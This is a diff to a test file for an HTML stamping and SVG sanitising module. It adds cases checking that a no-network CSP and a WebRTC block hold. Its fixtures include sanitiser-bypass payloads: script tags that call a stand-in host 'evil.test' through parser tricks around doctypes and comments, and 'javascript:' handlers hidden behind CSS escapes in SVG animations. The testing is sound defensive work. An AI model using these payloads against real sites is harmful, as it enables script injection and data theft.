@@ -1,7 +1,7 @@
 // The HTML stamp and the SVG clean-up (S-20), case by case: each known way an SVG runs script or reaches out, and where
 // the CSP tag goes in an HTML file. The generated cases are in safe-markup.property.test.ts.
 import { describe, expect, it } from 'vitest'
-import { HTML_CSP_META, HTML_FILE_CSP, cleanCss, cleanSvg, safeMarkup, stampHtml } from './safe-markup.ts'
+import { HTML_CSP_META, HTML_FILE_CSP, HTML_STAMP, cleanCss, cleanSvg, safeMarkup, stampHtml } from './safe-markup.ts'
 import { sniffType } from './sniff.ts'
 import demo from '../../public-demo/library/weekly-numbers-dashboard.html?raw'
 
@@ -10,18 +10,44 @@ const NS = 'xmlns="http://www.w3.org/2000/svg"'
 describe('stampHtml', () => {
   it('puts the no-network CSP right after the doctype, keeping everything else byte for byte', () => {
     const page = '<!DOCTYPE html>\n<html><head><script>document.title = "x"</script></head><body>hi</body></html>'
-    expect(stampHtml(page)).toBe(`<!DOCTYPE html>${HTML_CSP_META}\n<html><head><script>document.title = "x"</script></head><body>hi</body></html>`)
+    expect(stampHtml(page)).toBe(`<!DOCTYPE html>${HTML_STAMP}\n<html><head><script>document.title = "x"</script></head><body>hi</body></html>`)
   })
 
   it('puts it first when there is no doctype, after a byte order mark, and before a comment that never closes', () => {
-    expect(stampHtml('<p>hi</p>')).toBe(`${HTML_CSP_META}<p>hi</p>`)
-    expect(stampHtml('\ufeff<p>hi</p>')).toBe(`\ufeff${HTML_CSP_META}<p>hi</p>`)
-    expect(stampHtml('<!-- open <script>x</script>')).toBe(`${HTML_CSP_META}<!-- open <script>x</script>`)
-    expect(stampHtml('<!DOCTYPE html')).toBe(`${HTML_CSP_META}<!DOCTYPE html`)
+    expect(stampHtml('<p>hi</p>')).toBe(`${HTML_STAMP}<p>hi</p>`)
+    expect(stampHtml('\ufeff<p>hi</p>')).toBe(`\ufeff${HTML_STAMP}<p>hi</p>`)
+    expect(stampHtml('<!-- open <script>x</script>')).toBe(`${HTML_STAMP}<!-- open <script>x</script>`)
+    expect(stampHtml('<!DOCTYPE html')).toBe(`${HTML_STAMP}<!DOCTYPE html`)
   })
 
-  it('skips comments and processing instructions that lead to a doctype', () => {
-    expect(stampHtml('<!-- a --> <?x y?>\n<!doctype HTML><p>')).toBe(`<!-- a --> <?x y?>\n<!doctype HTML>${HTML_CSP_META}<p>`)
+  it('stamps before comments and processing instructions, even when a doctype follows them', () => {
+    expect(stampHtml('<!-- a --> <?x y?>\n<!doctype HTML><p>')).toBe(`${HTML_STAMP}<!-- a --> <?x y?>\n<!doctype HTML><p>`)
+  })
+
+  // Review round 1 (Neon, Sonnet): leads the old scan skipped but the HTML parser doesn't. Each ran its script with no
+  // CSP when the stored file was opened from a disk: the stamp landed after a doctype the parser never saw as one.
+  it('puts it at the very start when anything but ASCII whitespace stands before a doctype', () => {
+    const run = 'fetch("https://evil.test")'
+    const leads = [
+      `<?x><script>/*?> <!doctype html>*/${run}</script>`,
+      `<!--><script>/*--> <!doctype html>*/${run}</script>`,
+      `<!---><script>/*--> <!doctype html>*/${run}</script>`,
+      `<!--x--!><script>/*--> <!doctype html>*/${run}</script>`,
+      `\u00a0<!DOCTYPE html><script>${run}</script>`,
+      `\v<!DOCTYPE html><script>${run}</script>`,
+    ]
+    for (const page of leads) {
+      expect(stampHtml(page), JSON.stringify(page)).toBe(`${HTML_STAMP}${page}`)
+      expect(stampHtml(`\ufeff${page}`)).toBe(`\ufeff${HTML_STAMP}${page}`)
+    }
+    // ASCII whitespace before a doctype is what the parser skips too, so the stamp still goes after the doctype.
+    expect(stampHtml(' \t\n\f\r<!doctype html><p>')).toBe(` \t\n\f\r<!doctype html>${HTML_STAMP}<p>`)
+  })
+
+  it('keeps a stamp only where it would put one', () => {
+    for (const misplaced of [`<!-- c -->${HTML_STAMP}<script>x</script>`, `<?x?>${HTML_STAMP}<p>`, `\u00a0<!doctype html>${HTML_STAMP}<p>`, ` ${HTML_STAMP}<p>`]) {
+      expect(stampHtml(misplaced), JSON.stringify(misplaced)).toBe(`${HTML_STAMP}${misplaced}`)
+    }
   })
 
   it('changes nothing the second time, and the stamped page still sniffs as HTML', () => {
@@ -38,8 +64,28 @@ describe('stampHtml', () => {
   })
 
   it('the demo Library\'s sample dashboard is saved as a stamp would leave it', () => {
-    expect(demo.startsWith(`<!DOCTYPE html>${HTML_CSP_META}`)).toBe(true)
+    expect(demo.startsWith(`<!DOCTYPE html>${HTML_STAMP}`)).toBe(true)
     expect(stampHtml(demo)).toBe(demo)
+  })
+
+  // Review round 1 (Neon): a CSP doesn't cover WebRTC, so a page could still send data through a peer connection's
+  // ICE and STUN traffic. The stamp turns DNS prefetch off and takes the constructors away before any script of the page.
+  it('stamps the CSP first, then no DNS prefetch and a script that takes WebRTC away for good', () => {
+    expect(HTML_STAMP.startsWith(HTML_CSP_META)).toBe(true)
+    expect(HTML_STAMP).toContain('<meta http-equiv="x-dns-prefetch-control" content="off">')
+    const script = /<script>([\s\S]*)<\/script>$/.exec(HTML_STAMP)![1]!
+    const RTC = ['RTCPeerConnection', 'webkitRTCPeerConnection', 'mozRTCPeerConnection']
+    const win: Record<string, unknown> = { RTCPeerConnection: class {}, webkitRTCPeerConnection: class {} }
+    new Function('globalThis', script)(win)
+    for (const k of RTC) {
+      expect(win[k], k).toBeUndefined()
+      expect(Object.getOwnPropertyDescriptor(win, k)).toMatchObject({ value: undefined, writable: false, configurable: false })
+      expect(() => Object.defineProperty(win, k, { value: 1 })).toThrow(TypeError)
+    }
+    // The policy lets that inline script run, and keeps every frame, worker and object source closed.
+    expect(HTML_FILE_CSP).toContain("script-src 'unsafe-inline'")
+    expect(HTML_FILE_CSP).toMatch(/^default-src 'none';/)
+    expect(HTML_FILE_CSP).not.toMatch(/frame-src|child-src|worker-src|object-src/)
   })
 
   it('names no outside source and allows no fetch, form post or base address', () => {
@@ -100,6 +146,19 @@ describe('cleanSvg', () => {
     expect(cleanSvg(svg)).toBe(`<svg ${NS}><a><text>t</text></a><animate attributeName="x" from="0" to="10" dur="1s"/></svg>`)
   })
 
+  // Review round 1 (Neon): attributeName was checked as written, then run through cleanCss, which decoded its escapes
+  // into a live href or handler (and made the output change on a second pass).
+  it('drops an animation whose attributeName hides an address or a handler behind an escape', () => {
+    for (const an of ['h\\ref', 'h\\72 ef', 'xlink:h\\ref', 'o\\nload', 'HREF', 'style', ' href', 'x y']) {
+      const svg = `<svg ${NS}><a><set attributeName="${an}" to="javascript:alert(1)"/><animate attributeName="${an}" values="x"/><text>t</text></a></svg>`
+      const out = cleanSvg(svg)!
+      expect(out, an).toBe(`<svg ${NS}><a><text>t</text></a></svg>`)
+      expect(cleanSvg(out)).toBe(out)
+    }
+    const moving = `<svg ${NS}><rect><animate attributeName="stroke-width" values="1;2"/></rect></svg>`
+    expect(cleanSvg(moving)).toBe(moving)
+  })
+
   it('drops comments, processing instructions (an outside stylesheet), and a doctype with its own entities', () => {
     const svg = '<?xml version="1.0"?><?xml-stylesheet href="https://x.test/s.css"?><!DOCTYPE svg [<!ENTITY x "<script>alert(1)</script>">]>' +
       `<svg ${NS}><!-- note --><text>&x;</text></svg>`
@@ -142,7 +201,7 @@ describe('cleanCss', () => {
 
 describe('safeMarkup', () => {
   it('stamps HTML, cleans SVG and throws for any other type', () => {
-    expect(safeMarkup('text/html', '<p>')).toBe(`${HTML_CSP_META}<p>`)
+    expect(safeMarkup('text/html', '<p>')).toBe(`${HTML_STAMP}<p>`)
     expect(safeMarkup('image/svg+xml', '<svg onload="x"/>')).toBe(`<svg ${NS}/>`)
     expect(() => safeMarkup('text/plain', 'x')).toThrow()
   })
